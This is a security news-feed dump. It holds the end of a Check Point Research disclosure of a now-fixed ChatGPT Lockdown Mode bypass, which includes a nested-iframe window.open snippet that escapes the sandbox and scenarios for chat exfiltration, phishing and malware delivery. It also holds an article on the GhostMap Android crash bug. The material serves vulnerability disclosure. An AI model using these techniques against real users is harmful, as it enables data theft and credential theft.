-The sandbox is implemented in two nested iframes. If we look at the implementation, we see that the sandbox doesn’t restrict some actions in the iframe. For example, the allow-popups and allow-popups-to-escape-sandbox permissions are enabled.
-
-Figure 4 – Sandbox attribute of the HTML-preview iframes, showing the permissive popup tokens (highlighted).
-
-The popups are controlled in a different way. The sandbox scripts redefine the window.open function:
-
-window.open: h=>{if(!h)return null;const{location:f}=r;return an(o,f,h),null}
-
-Thanks to that, when the webpage displayed in the iframe tries to open a popup, ChatGPT does not allow this until the action is approved by the user. When the page tries to open a popup with empty URL or about:blank the function just returns null , and the user does not even see a notification.
-
-However, popups are not explicitly restricted by the iframe sandbox, because it has the allow-popups token.
-
-Therefore, if we could get a real window.open function, we would be able to open a popup, bypassing the HTML sandbox restrictions, and even the Lockdown Mode. In fact, we can create a one more nested iframe inside our sandboxed page, and use its contentWindow.open function:
-
-window.open(""about:blank""); // blocked // creating a nested iframe var f = document.createElement('iframe'); document.body.appendChild(f); f.contentWindow.open(""about:blank""); // works
-
-Further, having managed to open a pop-up window, the attacker can place arbitrary HTML code in it, which will no longer be executed in the sandbox, since the token allow-popups-to-escape-sandbox is present.
-
-Attack surface: data exfiltration, phishing and malware downloding in a trusted interface.
-
-This vulnerability opens a wide attack surface. It could enable the covert theft of entire chat history and uploaded files, the distribution of malware disguised as a legitimate update, and even credential theft. Below, we walk through several scenarios and explain how each one works.
-
-Malware Delivery Through a Spoofed Application Window
-
-Typically, default browser settings prevent JavaScript from opening pop-up windows. Opening a new window normally requires an explicit user action, such as clicking a link or a button.
-
-An attacker needs to implement a plausible decoy to trick the user into clicking on a generated preview. Since the attacker controls the content of the generated page, crafting a convincing lure is straightforward. The window that opens will retain the ChatGPT application’s icon, while the title is controlled by an attacker, creating the impression that the user is still interacting with the ChatGPT application. This, for example, can be used to trick the user to download malware disguised as an application update. The ChatGPT Classic app does not allow automatic file downloads, so to download a file, the user must additionally click on the link.
-
-Video 2 – Malware delivery through a spoofed ChatGPT window.
-
-This scenario is even easier to implement in a browser, as automatic downloads are not blocked. Furthermore, the victim doesn’t even need to have an account, and the attacker only needs to share a chat containing a malicious page, making any clicks on content in shared chats dangerous:
-
-Video 3 – Malware delivery through a shared chat.
-
-Zero-Click Exploitation in ChatGPT Classic
-
-We found that window.open in the Electron-based ChatGPT Classic application works even without a user gesture. This makes the vulnerability significantly more dangerous: an attacker could silently exfiltrate data without requiring any interaction from the user, simply having a conversation would be enough to trigger the attack. This is demonstrated in Video 1, where a malicious GPT silently leaks chat messages to an attacker-controlled server.
-
-Beyond that, we also found it was possible to reload content in the main ChatGPT application window and perform certain actions on behalf of the user, such as forcibly signing them out of their account. This could allow an attacker to craft a convincing lure and trick the user into re-authenticating on an attacker-controlled page, thereby silently stealing their credentials.
-
-Video 4 – Credential theft.
-
-Conclusion
-
-Check Point Research responsibly disclosed this vulnerability to OpenAI. On September 18, 2026, OpenAI informed us that it had deployed a fix by removing the allow-popups and allow-popups-to-escape-sandbox permissions from the outer HTML-preview sandbox iframe. We subsequently retested the issue and confirmed that the exploitation technique described in this article no longer works.
-
-As AI assistants evolve into full execution environments, running code in the cloud and rendering content on the client side, all while handling medical records, financial data, and other highly sensitive information, every new capability expands the attack surface, including features built purely for convenience.
-
-Guardrails and the built-in security features of AI agents and applications help mitigate threats, but they still offer no absolute guarantee of protection. That is worth remembering before entrusting AI with sensitive information or granting it full access to your computer. Securing these systems requires looking beyond individual features and considering the platform as a whole. The benefits of modern AI assistants are enormous, but adopting them safely demands careful attention to every layer, including the ones users never think about.
-
-The post ChatGPT Lockdown Mode Bypass: Phishing, Malware Delivery, and Silent Data Exfiltration appeared first on Check Point Research."
-9e0cfc289e3f,9e0cfc289e3f,2026-11-05 10:15 UTC,Vulnerabilities & Patching,,Infosecurity Magazine,Mobile Security; Vulnerability Management,Article,GhostMap Bug Leaves Android Phones Stuck in Reboot Loop,https://www.infosecurity-magazine.com/news/ghostmap-bug-android-phones-stuck/,Security experts have warned of a new vulnerability in Android smartphones which could plunge devices into a crash loop that can only be fixed by forcing a factory reset,"Security experts have warned of a new vulnerability in Android smartphones which could plunge devices into a crash loop that can only be fixed by forcing a factory reset.
-
-Bitdefender said it discovered the issue when an Android package (APK) it collected from the wild crashed the emulators in its labs. It found that the problem wasn’t malware, but a bug in the Android OS itself.
-
-“The operating system mishandles two fields inside a ZIP entry, the compression method and the declared uncompressed length. Reading such an entry causes a SIGBUS (a signal sent by the CPU to stop a process that accesses an invalid memory space) in whichever process touches the file,” it explained in a blog post.
-
-“We call it GhostMap: the malformed entry causes Android to map the file across memory that was never allocated, and the crash occurs when a process reads from that empty space.”
-
-Read more on Android bugs: Google API Keys Quietly Gain Access to Gemini on Android Devices.
-
-Bitdefender said that the crash loop persists after a reboot and continues in safe mode, meaning the only way out is a factory reset which erases all locally stored data.
-
-The bug affects all Android versions from Android 10 and above, but Google has so far failed to address it, claiming the issue is outside the scope of a security fix, the report noted.
-
-It was notified by the security vendor on August 20.
-
-How Threat Actors Could Abuse GhostMap
-
-Bitdefender warned that cybercriminals could theoretically hide the technique in a fake app to disable a victim’s phone, or use the threat of GhostMap as leverage for extortion.
-
-It shared several possible scenarios:
-
-Brick a victim’s phone by first creating a malicious app containing a deliberately malformed resource that Android’s system service needs to read. When it does, the resource triggers a crash in system_server which renders the phone unusable. This could be used for extortion
-
-Make a malicious app impossible to remove. In this scenario an icon contains a malformed resource which triggers a crash when Android tries to display it. The launcher, the app list in Settings, and the app's own info screen all crash when the user tries to access them to uninstall
-
-Disable security tools. Mobile security apps, malware-analysis sandboxes and automated scanning pipelines need to use Android's resource-parsing code to examine suspect apps. By embedding a malformed resource in an APK, hackers could trigger GhostMap to crash anything inspecting it
-
-Delivery through an app update. An app looks trusted on download but, in theory, the malformed file could be introduced later. That would mean it could pass app-store checks and security scans to infect a much larger number of potential victims at once
-
-“This is a flaw in Android itself and, as of publication, no fix is available, so users have limited options on the device to prevent it. The most practical defense is to recognize the file before the bug is triggered,” Bitdefender concluded.
-
-“That's possible because the malformation is visible in the file's structure, without installing or running the app. A scanner can distinguish a crafted file from a normal one by inspecting it, not by executing it.”
-
-The vendor detects this issue as Android.Riskware.Ghostmap.rA."
-32b146c95de0,32b146c95de0,2026-11-05 08:00 UTC,Vulnerabilities & Patching,SonicWall,Google News: SonicWall,Vulnerability Management,Article,"Cisco, WatchGuard Release Patches; SonicWall Won’t Fix GMS Flaws",https://news.google.com/rss/articles/CBMilgFBVV95cUxOVEllT2o4bnFvQmY2Q280UHJZZmVlWXZCR3R2algwdWRzZ2kxVlhZd1lnMGFYVldPQWdrcWNNbTlTWnBKOGdkc0lEZUIyMFRFYll3d3Ixb3JPMW1TU3lIVU1rLTljS0xCQllTS3ByYzhwLWhqRzlfQjYteGlIWWVHbWp1Y3B2SEdsaHBVUlFNSldMallJZ3fSAZsBQVVfeXFMUE1NZmxpZmFmTVlZRTRwSjU3WEQycWRKSnZjbzJuT0RLWDZaMEFiVEExV0tyOUhldXR5cVBkaVRWM0tiS244blVoNWx1bFk4RUw1Ujc5aFA2amNEV25USEZNUUh1YlZibEJCTTE1MnJlb2hTWWs1OHA1T3Fab043aGZkOFNNWnhnS2VjTUlKSWpfQzNBQjVqV1ZHeTQ?oc=5,,
-d8a72e537c33,d8a72e537c33,2026-11-05 08:00 UTC,Vulnerabilities & Patching,SonicWall,Google News: SonicWall,Vulnerability Management,Article,SonicWall GMS Flaws Unpatched After End of Life,https://news.google.com/rss/articles/CBMifkFVX3lxTE1BRjBTYVBBQjlPREZXN0pkY0JsUERhZ01NTXhxNlVGMUlCSFlPcGpoSlBjOVVqMnpseUxwMU5xQVhVTG0yUXI0RjFKeUpTck10a0RYbzRDTmRlX1cxcEhLb3VCR1NlRENvTUJPaHV1MWg2bjNFcVpTSjJucjlRQQ?oc=5,,
